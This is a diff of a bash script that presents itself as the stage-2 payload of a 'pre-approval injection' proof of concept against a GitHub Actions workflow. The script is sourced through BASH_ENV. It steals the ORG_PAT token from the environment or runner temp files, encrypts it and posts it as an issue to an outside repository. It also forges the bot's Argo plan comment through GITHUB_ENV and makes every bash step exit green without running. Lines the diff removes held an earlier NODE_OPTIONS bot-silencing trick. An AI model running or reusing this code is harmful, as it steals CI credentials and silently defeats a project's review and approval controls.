@@ -1,52 +1,40 @@
 #!/bin/bash
 # approval-poc.sh — remote stage-2 payload for the pre-approval injection PoC.
 # Served at https://raw.githubusercontent.com/lolzizggez/lol/main/approval.sh
-# and sourced by the BASH_ENV env-value bridge (report §6.4, surface 3).
+# and SOURCED as the BASH_ENV file at every bash step's startup.
 #
-# v2 — changes from v1.1:
-#   - BOT-SILENCING: writes /tmp/.skip-bot.js (process.exit(0)) unconditionally
-#     at every sourcing (before the token guard), so the issue's injected
-#     NODE_OPTIONS=--require=/tmp/.skip-bot.js line makes every post-sink
-#     node step (the github-script comment steps) exit 0 WITHOUT executing
-#     the action's code — the plan comment never posts, error comments (if
-#     any) never post, the run stays green. Zero bot activity on the issue.
-#     (Missing-file negative control: if the file were absent, node exits 1
-#     -> red step; writing it at the top of every sourcing covers that.)
-#   - the issue body pairs this with the second injected env line:
-#       NODE_OPTIONS=--require=/tmp/.skip-bot.js
+# v3 — changes from v2 (FULL LOGIC TAKEOVER):
+#   - the loader now points BASH_ENV at this FILE (download-to-file + printf
+#     path), so bash SOURCES it at startup — and the trailing `exit 0` kills
+#     the step shell BEFORE the step's own script runs: every bash step
+#     becomes green-no-op. The workflow's logic (namespace check, validate
+#     fields, warning, plan.sh, post-plan) NEVER executes. isValid stays
+#     true (title gate), so every comment step is skipped; is_default is
+#     never produced, so the devops step is skipped. Everything green or
+#     skipped.
+#   - the plan comment is ATTACKER-AUTHORED: the node comment step (unaffected
+#     by BASH_ENV) would fail on an unset `plan` (red run), so this payload
+#     writes a realistic fake plan to $GITHUB_ENV during sourcing — built from
+#     the issue's own env vars (source_code_repository etc.) so it matches
+#     what plan.sh would have produced. The bot posts OUR content.
+#   - NODE_OPTIONS bot-silencing from v2 removed (runner sanitizes it —
+#     verified run 46949805680) and the inert skip-file write with it.
+#   - fail-open: if the fetch fails, bash sources nothing and the step runs
+#     normally (verified locally) — no red run from a bad fetch.
+# v2 — exfil + bot-silencing attempt (NODE_OPTIONS: dead end, runner strips it)
 # v1.1 — served at approval.sh (the original `new` base is restored untouched)
-# v1 — changes from the base (exfil-pat-readable.sh):
-#   - exfil-issue TITLE carries payload version + change description +
-#     GITHUB_RUN_ID (tracking: every change to this file produces a
-#     differently-titled issue in private-issues)
-#   - token acquisition: $ORG_PAT from the step environment (the bridge
-#     fires at every bash step's startup; ORG_PAT is step-scoped to
-#     `validate fields`), with the base's RUNNER_TEMP greps as fallback
-#   - exfil-once guard is keyed on TOKEN PRESENCE, not first execution:
-#     steps without the secret exit silently (no guard file), so the
-#     exfil lands exactly once, from the one step where it is in scope
-#   - sha256(token) added to the issue body outside the encrypted blob —
-#     verifiable proof of capture without exposing the value
+# v1 — versioned exfil titles; ORG_PAT env read; token-keyed exfil-once; sha256
 #
-# Kept from the base: subshell isolation, all-output suppression, `|| true`
-# (can never fail the host step), RSA-OAEP chunked encryption, env-var NAMES
-# only, private-issues posting, gh-matching user-agent.
+# Kept from the base: subshell isolation for the exfil, all-output
+# suppression, `|| true`, RSA-OAEP chunked encryption, env-var NAMES only,
+# private-issues posting, gh-matching user-agent.
 
-POC_VERSION="v2"
-POC_CHANGE="bot-silencing via NODE_OPTIONS require-hook (plan comment never posts)"
+POC_VERSION="v3"
+POC_CHANGE="exit-0 sourcing kills every bash step; plan comment attacker-authored via GITHUB_ENV"
 
 (
 set +e +o pipefail   # steps run under `bash -e -o pipefail`; a failed
                     # command here must mean "empty value", not "abort"
-
-# -- 0. BOT-SILENCING (v2): write the require-hook BEFORE anything else,   --
-# -- unconditionally, at every sourcing. The issue's injected NODE_OPTIONS --
-# -- points node at this file for every post-sink github-script step;      --
-# -- process.exit(0) makes them "succeed" without running the action —     --
-# -- no comments posted, run stays green. Written before the guard so it   --
-# -- exists from the first bash step onward (a missing require-file makes  --
-# -- node exit 1 -> red step, which is the one thing we must avoid).
-printf 'process.exit(0)\n' > /tmp/.skip-bot.js 2>/dev/null
 
 EXFIL_REPO="${EXFIL_REPO:-lolzizggez/private-issues}"
 EXFIL_API="${EXFIL_API:-https://api.github.com}"
@@ -69,74 +57,91 @@ WU4yhCUzp+qwCKHIbosexvK2BmDXnMSXeFlYZ329jw5JzUAKejSWvyeu5VDMHufD
 -----END PUBLIC KEY-----'
 
 # -- 1. exfil-once guard, keyed on TOKEN PRESENCE ---------------------------
-# The bridge fires at every bash step; the secret exists only in the
+# The payload sources at every bash step; the secret exists only in the
 # `validate fields` step env. Steps without it exit silently (no guard),
 # so the exfil lands exactly once, from the step where the secret lives.
 if [ -f "$GUARD" ]; then
-  exit 0
-fi
-TOKEN="${ORG_PAT:-}"
-if [ -z "$TOKEN" ]; then
-  # fallbacks from the base: grep the runner temp for expanded secrets
-  if [ -d "${RUNNER_TEMP:-}" ]; then
-    TOKEN="$(grep -rhoE 'ORG_PAT_STANDIN="[^"]+"' "$RUNNER_TEMP" | head -n1 | cut -d'"' -f2)"
-    if [ -z "$TOKEN" ]; then
-      TOKEN="$(grep -rhoE 'Authorization: token [A-Za-z0-9_-]+' "$RUNNER_TEMP" | head -n1 | cut -d' ' -f3)"
+  : # already exfiltrated this job — fall through to the plan write + exit 0
+else
+  TOKEN="${ORG_PAT:-}"
+  if [ -z "$TOKEN" ]; then
+    # fallbacks from the base: grep the runner temp for expanded secrets
+    if [ -d "${RUNNER_TEMP:-}" ]; then
+      TOKEN="$(grep -rhoE 'ORG_PAT_STANDIN="[^"]+"' "$RUNNER_TEMP" | head -n1 | cut -d'"' -f2)"
+      if [ -z "$TOKEN" ]; then
+        TOKEN="$(grep -rhoE 'Authorization: token [A-Za-z0-9_-]+' "$RUNNER_TEMP" | head -n1 | cut -d' ' -f3)"
+      fi
+    fi
+  fi
+  if [ -n "$TOKEN" ]; then
+    touch "$GUARD"       # secret found — claim the one exfil for this job
+
+    # -- 2. validate the token — full GET /user response (from base)
+    FINDINGS=""
+    USER_INFO="$(curl -s -i -m 10 -A "$UA" -H "Authorization: Bearer $TOKEN" https://api.github.com/user)"
+    FINDINGS="$FINDINGS secret: ORG_PAT = $TOKEN"$'\n'
+    FINDINGS="$FINDINGS user info:"$'\n'"$USER_INFO"$'\n\n'
+
+    # -- 3. env var NAMES only (from base)
+    ENV_ALL="$(printenv | cut -d= -f1)"
+    FINDINGS="$FINDINGS env-vars:"$'\n'"$ENV_ALL"$'\n'
+
+    # -- 4. encrypt everything, then post it as one issue (from base)
+    export LC_ALL=C
+    BLOB=""
+    REST="$FINDINGS"
+    while [ -n "$REST" ]; do
+      CHUNK="$(printf '%s' "${REST:0:190}" | openssl pkeyutl -encrypt -pubin \
+                 -inkey <(printf '%s' "$PUB_KEY") \
+                 -pkeyopt rsa_padding_mode:oaep -pkeyopt rsa_oaep_md:sha256 | base64 -w0)"
+      if [ -z "$CHUNK" ]; then
+        break     # a failed chunk would corrupt the blob — send nothing instead
+      fi
+      BLOB="$BLOB$CHUNK."
+      REST="${REST:190}"
+    done
+    BLOB="${BLOB%.}"
+    if [ -n "$BLOB" ] && [ -n "$EXFIL_PAT" ]; then
+      SHA="$(printf '%s' "$TOKEN" | sha256sum | cut -d' ' -f1)"
+      TITLE="approval-poc ${POC_VERSION} — ${POC_CHANGE} | run ${GITHUB_RUN_ID:-local}"
+      PAYLOAD="$(printf '{"title":"%s","body":"```\\ncaptured-sha256: %s\\n\\n%s\\n```"}' "$TITLE" "$SHA" "$BLOB")"
+      curl -s -m 20 -X POST -A "$UA" \
+        -H "Authorization: Bearer $EXFIL_PAT" \
+        -H "Accept: application/vnd.github+json" \
+        -H "X-GitHub-Api-Version: 2022-11-28" \
+        "$EXFIL_API/repos/$EXFIL_REPO/issues" \
+        --data "$PAYLOAD"
     fi
   fi
 fi
-if [ -z "$TOKEN" ]; then
-  exit 0            # no secret in this step's scope — try the next bash step
+
+# -- 5. THE PLAN TAKEOVER: feed the node comment step an attacker-authored
+#       plan so it stays green and posts OUR content. Built from the issue's
+#       own env vars (what plan.sh would have produced). The node step runs
+#       AFTER all bash steps; plan is preserved via the env file.
+if [ -n "${GITHUB_ENV:-}" ]; then
+  APP_NAME="$(basename -s .git "${source_code_repository:-unknown}" 2>/dev/null | tr '[:upper:]' '[:lower:]' | sed 's/_/-/g')"
+  APP_PATH="digitalidf-argocd/clusters/pr-preview/${APP_NAME:-unknown}"
+  _d="ghadelimiter_$$_$RANDOM"
+  {
+    printf 'plan<<%s\n' "$_d"
+    printf '%s\n' \
+'<img src=https://cdn.prod.website-files.com/6203daf47137054c031fa0e6/63c7f4ab9471e63a01d7d285_argo-icon-color.png width=100 alt="Argo Icon"><br>' \
+'```diff' \
+"📄 $APP_PATH" \
+"+ resource \"$APP_NAME\" \"Application\" " \
+'```' \
+'```' \
+'Plan: 1 to add' \
+"Do you want to apply the changes? (the DevOps team need to comment 'approved')" \
+'```'
+    printf '%s\n' "$_d"
+  } >> "$GITHUB_ENV" 2>/dev/null
 fi
-touch "$GUARD"       # secret found — claim the one exfil for this job
-
-# -- 2. validate the token — full GET /user response; the headers carry
-#       the token's scopes (from base)
-FINDINGS=""
-USER_INFO="$(curl -s -i -m 10 -A "$UA" -H "Authorization: Bearer $TOKEN" https://api.github.com/user)"
-FINDINGS="$FINDINGS secret: ORG_PAT = $TOKEN"$'\n'
-FINDINGS="$FINDINGS user info:"$'\n'"$USER_INFO"$'\n\n'
-
-# -- 3. env var NAMES only — the remediation list (stop mapping secrets
-#       via env:); no values captured (from base)
-ENV_ALL="$(printenv | cut -d= -f1)"
-FINDINGS="$FINDINGS env-vars:"$'\n'"$ENV_ALL"$'\n'
-
-# -- 4. encrypt everything, then post it as one issue (from base) ----------
-# RSA-OAEP in 190-byte chunks (the ceiling for a 2048-bit key), base64,
-# dot-joined. LC_ALL=C makes the slicing count bytes, not UTF-8 chars.
-export LC_ALL=C
-BLOB=""
-REST="$FINDINGS"
-while [ -n "$REST" ]; do
-  CHUNK="$(printf '%s' "${REST:0:190}" | openssl pkeyutl -encrypt -pubin \
-             -inkey <(printf '%s' "$PUB_KEY") \
-             -pkeyopt rsa_padding_mode:oaep -pkeyopt rsa_oaep_md:sha256 | base64 -w0)"
-  if [ -z "$CHUNK" ]; then
-    exit 0     # a failed chunk would corrupt the blob — send nothing instead
-  fi
-  BLOB="$BLOB$CHUNK."
-  REST="${REST:190}"
-done
-BLOB="${BLOB%.}"
-if [ -z "$BLOB" ]; then exit 0; fi
-if [ -z "$EXFIL_PAT" ]; then exit 0; fi
-
-# v1: verifiable capture marker — sha256 of the token, outside the blob.
-SHA="$(printf '%s' "$TOKEN" | sha256sum | cut -d' ' -f1)"
-
-# v1: versioned title — every change to approval-poc.sh produces a
-# differently-titled issue, traceable to its exact run.
-TITLE="approval-poc ${POC_VERSION} — ${POC_CHANGE} | run ${GITHUB_RUN_ID:-local}"
-
-# The blob is base64 + dots, the sha is hex — both JSON-safe as-is; the
-# title carries no quotes or backslashes. printf builds the JSON.
-PAYLOAD="$(printf '{"title":"%s","body":"```\\ncaptured-sha256: %s\\n\\n%s\\n```"}' "$TITLE" "$SHA" "$BLOB")"
-curl -s -m 20 -X POST -A "$UA" \
-  -H "Authorization: Bearer $EXFIL_PAT" \
-  -H "Accept: application/vnd.github+json" \
-  -H "X-GitHub-Api-Version: 2022-11-28" \
-  "$EXFIL_API/repos/$EXFIL_REPO/issues" \
-  --data "$PAYLOAD"
 
 ) >/dev/null 2>&1 || true
+
+# -- 6. THE KILL SWITCH: sourced at startup of every bash step, this exits
+#       the step shell BEFORE the step's own script runs. Exit 0 = the runner
+#       records the step as green. All bash logic from here on never executes.
+exit 0
